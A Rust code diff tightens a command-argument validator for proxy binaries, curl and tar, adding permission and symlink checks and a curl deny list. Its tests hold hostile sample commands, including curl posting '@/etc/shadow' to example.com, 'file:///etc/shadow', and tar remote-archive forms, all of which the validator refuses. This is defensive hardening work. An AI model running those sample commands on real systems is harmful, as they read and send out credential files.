@@ -134,15 +134,10 @@ pub fn validate_argv(argv: &[&str]) -> io::Result<()> {
             || (base == "sing-box"
                 && (*prog == "/usr/local/bin/sing-box"
                     || prog.ends_with("/usr/local/bin/sing-box")));
-        if managed
-            && !matches!(
-                *prog,
-                "/usr/local/bin/xray"
-                    | "/usr/local/bin/sing-box"
-                    | "/usr/local/bin/cloudflared"
-                    | "/usr/local/bin/wgcf"
-            )
-        {
+        if managed {
+            // ds71: canonical /usr/local/bin paths get the same
+            // trust checks as sandbox-prefixed ones (previously
+            // skipped entirely).
             // Sandbox-prefixed managed path (leg2 residual 5): the
             // suffix alone cannot distinguish a sandbox root from
             // /tmp/evil. When the binary exists, it must be owned
@@ -168,9 +163,17 @@ pub fn validate_argv(argv: &[&str]) -> io::Result<()> {
                     match std::fs::symlink_metadata(&cur) {
                         Ok(m) => {
                             let euid = unsafe { libc::geteuid() };
+                            // ds71: group/world-writable ancestor
+                            // lets another local user swap the tree
+                            // (sticky world-writable /tmp excepted:
+                            // sticky bars deleting others' entries).
+                            let mode = m.permissions().mode();
+                            let writable = mode & 0o022;
+                            let sticky_tmp = mode & 0o1000 != 0 && writable == 0o002;
                             if m.file_type().is_symlink()
                                 || !m.is_dir()
                                 || (m.uid() != 0 && m.uid() != euid)
+                                || (writable != 0 && !sticky_tmp)
                             {
                                 return Err(io::Error::new(
                                     io::ErrorKind::InvalidInput,
@@ -181,20 +184,52 @@ pub fn validate_argv(argv: &[&str]) -> io::Result<()> {
                                 ));
                             }
                         }
-                        // Missing/unreadable ancestor: spawn will
-                        // fail honestly, but keep checking deeper
-                        // components rather than blessing the rest.
-                        Err(_) => continue,
+                        // ds71: missing ancestor (fictional
+                        // RecordExecutor path; spawn fails honestly)
+                        // keeps checking deeper components; any
+                        // other metadata error fails closed.
+                        Err(e) if e.kind() == io::ErrorKind::NotFound => continue,
+                        Err(e) => {
+                            return Err(io::Error::new(
+                                io::ErrorKind::InvalidInput,
+                                format!(
+                                    "managed program {prog} ancestor {} unreadable ({e}); refusing",
+                                    cur.display()
+                                ),
+                            ));
+                        }
                     }
                 }
             }
-            if let Ok(m) = std::fs::symlink_metadata(prog) {
-                if m.file_type().is_symlink() {
-                    return Err(io::Error::new(
-                        io::ErrorKind::InvalidInput,
-                        format!("managed program {prog} is a symlink; refusing"),
-                    ));
-                }
+            if let Ok(m0) = std::fs::symlink_metadata(prog) {
+                // ds71: sandbox-prefixed symlink refused outright;
+                // canonical symlink must resolve to a trusted file.
+                let canonical = matches!(
+                    *prog,
+                    "/usr/local/bin/xray"
+                        | "/usr/local/bin/sing-box"
+                        | "/usr/local/bin/cloudflared"
+                        | "/usr/local/bin/wgcf"
+                );
+                let m = if m0.file_type().is_symlink() {
+                    if !canonical {
+                        return Err(io::Error::new(
+                            io::ErrorKind::InvalidInput,
+                            format!("managed program {prog} is a symlink; refusing"),
+                        ));
+                    }
+                    match std::fs::metadata(prog) {
+                        Ok(m) => m,
+                        Err(e) => {
+                            return Err(io::Error::new(
+                                io::ErrorKind::InvalidInput,
+                                format!("managed program {prog} unresolvable ({e}); refusing"),
+                            ));
+                        }
+                    }
+                } else {
+                    m0
+                };
                 let euid = unsafe { libc::geteuid() };
                 if !m.is_file()
                     || (m.uid() != 0 && m.uid() != euid)
@@ -333,6 +368,13 @@ pub fn validate_argv(argv: &[&str]) -> io::Result<()> {
             "--upload-flags",
             "--use-ascii",
             "--variable",
+            // ds71: local-file read / credential-store options.
+            "--netrc",
+            "--etag-compare",
+            "--etag-save",
+            "--oauth2-bearer",
+            "--login-options",
+            "--delegation",
         ];
         // H-20: a `--config -` invocation carries its payload
         // (data/header/request/url) inside the config stdin, off
@@ -357,6 +399,8 @@ pub fn validate_argv(argv: &[&str]) -> io::Result<()> {
                         | "--data-raw"
                         | "--data-urlencode"
                         | "--request"
+                        | "--json"
+                        | "--url-query"
                         | "-d"
                         | "-X"
                 ) || (a.starts_with('-')
@@ -387,10 +431,81 @@ pub fn validate_argv(argv: &[&str]) -> io::Result<()> {
                 }
                 continue;
             }
+            // ds71: @file data/header syntax reads local files into
+            // the request (@- stdin stays legal: DoH probe), local
+            // schemes are refused, and --proto pins may only name
+            // http/https.
+            {
+                const AT_FILE_OPTS: &[&str] = &[
+                    "--data",
+                    "--data-ascii",
+                    "--data-binary",
+                    "--data-raw",
+                    "--data-urlencode",
+                    "--header",
+                    "--json",
+                    "-d",
+                    "-H",
+                ];
+                let value: Option<&str> = if let Some((_, v)) = a.split_once('=') {
+                    Some(v)
+                } else if AT_FILE_OPTS.contains(&long)
+                    || matches!(long, "--proto" | "--proto-redir")
+                {
+                    it.clone().next().copied()
+                } else {
+                    None
+                };
+                if AT_FILE_OPTS.contains(&long) {
+                    if let Some(v) = value {
+                        let at_file = (v.starts_with('@') && v != "@-")
+                            || (long == "--data-urlencode"
+                                && v.split_once('@').is_some_and(|(n, f)| {
+                                    !n.is_empty()
+                                        && !n.contains('=')
+                                        && f != "-"
+                                        && !f.is_empty()
+                                }));
+                        if at_file {
+                            return Err(io::Error::new(
+                                io::ErrorKind::InvalidInput,
+                                format!("curl {a} refused: @file reads local files (ds71)"),
+                            ));
+                        }
+                    }
+                }
+                if matches!(long, "--proto" | "--proto-redir") {
+                    if let Some(v) = value {
+                        let ok = v
+                            .trim_start_matches('=')
+                            .split(',')
+                            .all(|p| matches!(p, "http" | "https"));
+                        if !ok {
+                            return Err(io::Error::new(
+                                io::ErrorKind::InvalidInput,
+                                format!("curl {a} refused: --proto only http/https (ds71)"),
+                            ));
+                        }
+                    }
+                }
+                if let Some((scheme, _)) = a.split_once("://") {
+                    if !scheme.is_empty()
+                        && scheme
+                            .bytes()
+                            .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'+' | b'-' | b'.'))
+                        && !matches!(scheme, "http" | "https")
+                    {
+                        return Err(io::Error::new(
+                            io::ErrorKind::InvalidInput,
+                            format!("curl {a} refused: non-http(s) scheme (ds71)"),
+                        ));
+                    }
+                }
+            }
             if CURL_REFUSED.contains(&long)
                 || matches!(
                     *a,
-                    "-T" | "-F" | "-J" | "-O" | "-D" | "-c" | "-x" | "-E" | "-b" | "-U"
+                    "-T" | "-F" | "-J" | "-O" | "-D" | "-c" | "-x" | "-E" | "-b" | "-U" | "-n"
                 )
                 || (a.starts_with('-')
                     && !a.starts_with("--")
@@ -398,7 +513,7 @@ pub fn validate_argv(argv: &[&str]) -> io::Result<()> {
                     && a[1..].chars().any(|c| {
                         matches!(
                             c,
-                            'T' | 'F' | 'O' | 'J' | 'K' | 'x' | 'D' | 'c' | 'E' | 'b' | 'U'
+                            'T' | 'F' | 'O' | 'J' | 'K' | 'x' | 'D' | 'c' | 'E' | 'b' | 'U' | 'n'
                         )
                     }))
             {
@@ -589,15 +704,23 @@ fn validate_guard_argv(base: &str, argv: &[&str]) -> io::Result<()> {
             // --force-local first (N-25): a colon in the archive
             // path is never remote-shell syntax. Legacy shapes
             // without it stay valid for recorded plans.
-            let a: &[&str] = if args.first() == Some(&"--force-local") {
-                &args[1..]
-            } else {
-                args
+            let force_local = args.first() == Some(&"--force-local");
+            let a: &[&str] = if force_local { &args[1..] } else { args };
+            // ds71: without --force-local, GNU tar reads host:path
+            // (colon before any slash) as a remote archive. Real
+            // callers pass absolute paths or "-"; refuse the
+            // remote shape in the validator itself.
+            let archive_ok = |v: &str| {
+                force_local
+                    || v == "-"
+                    || v.starts_with('/')
+                    || !v.split('/').next().is_some_and(|head| head.contains(':'))
             };
-            (a.len() == 2 && a[0] == "-tf" && !a[1].starts_with('-'))
+            (a.len() == 2 && a[0] == "-tf" && !a[1].starts_with('-') && archive_ok(a[1]))
                 || (a.len() == 5
                     && a[0] == "-xf"
                     && !a[1].starts_with('-')
+                    && archive_ok(a[1])
                     && a[2] == "-C"
                     && !a[3].starts_with('-')
                     && !a[4].starts_with('-')
@@ -606,6 +729,7 @@ fn validate_guard_argv(base: &str, argv: &[&str]) -> io::Result<()> {
                 || (a.len() == 6
                     && a[0] == "-xf"
                     && !a[1].starts_with('-')
+                    && archive_ok(a[1])
                     && a[2] == "-C"
                     && !a[3].starts_with('-')
                     && a[4] == "--"
@@ -3783,5 +3907,54 @@ mod audit19_live {
         let r = validate_argv(&[&prog_s, "run", "-test", "-config", "/tmp/c.json"]);
         let _ = std::fs::remove_dir_all(&base);
         assert!(r.is_err(), "symlinked ancestor must refuse, got {r:?}");
+    }
+    #[test]
+    fn ds71_tar_remote_colon_and_curl_file_read_refused() {
+        for bad in [
+            vec!["tar", "-tf", "host:/tmp/a.tar"],
+            vec!["tar", "-xf", "host:a.tar", "-C", "/tmp/d", "xray"],
+            vec!["curl", "--data-binary", "@/etc/shadow", "https://example.com/"],
+            vec!["curl", "--data", "@/etc/shadow", "https://example.com/"],
+            vec!["curl", "-d", "@/etc/shadow", "https://example.com/"],
+            vec!["curl", "--header", "@/etc/shadow", "https://example.com/"],
+            vec!["curl", "-H", "@/etc/shadow", "https://example.com/"],
+            vec!["curl", "--data-urlencode", "x@/etc/shadow", "https://example.com/"],
+            vec!["curl", "--netrc", "https://example.com/"],
+            vec!["curl", "-n", "https://example.com/"],
+            vec!["curl", "--etag-compare", "/etc/shadow", "https://example.com/"],
+            vec!["curl", "file:///etc/shadow"],
+            vec!["curl", "--proto", "=file,https", "https://example.com/"],
+            vec!["curl", "--config", "-", "--json", "SECRET", "https://example.com/"],
+            vec!["curl", "--config=-", "--json=SECRET", "https://example.com/"],
+            vec!["curl", "--config", "-", "--url-query", "x=SECRET", "https://example.com/"],
+        ] {
+            assert!(validate_argv(&bad).is_err(), "{bad:?} must refuse");
+        }
+        for ok in [
+            vec!["tar", "-tf", "/tmp/a:b.tar"],
+            vec!["tar", "--force-local", "-tf", "a:b.tar"],
+            vec!["curl", "--data-binary", "@-", "https://example.com/"],
+            vec!["curl", "-H", "Accept: application/json", "https://example.com/"],
+            vec!["curl", "--proto", "=https", "https://example.com/"],
+        ] {
+            assert!(validate_argv(&ok).is_ok(), "{ok:?} must stay allowed");
+        }
+    }
+    #[test]
+    fn ds71_managed_group_writable_ancestor_refused() {
+        let base = std::env::temp_dir().join(format!("abox-ds71-live-{}", std::process::id()));
+        let _ = std::fs::remove_dir_all(&base);
+        let bin = base.join("usr/local/bin");
+        std::fs::create_dir_all(&bin).unwrap();
+        std::fs::write(bin.join("xray"), b"fake").unwrap();
+        {
+            use std::os::unix::fs::PermissionsExt;
+            std::fs::set_permissions(bin.join("xray"), std::fs::Permissions::from_mode(0o755)).unwrap();
+            std::fs::set_permissions(&bin, std::fs::Permissions::from_mode(0o775)).unwrap();
+        }
+        let prog = bin.join("xray").to_string_lossy().into_owned();
+        let r = validate_argv(&[&prog, "vlessenc"]);
+        let _ = std::fs::remove_dir_all(&base);
+        assert!(r.is_err(), "group-writable ancestor must refuse, got {r:?}");
     }
 }
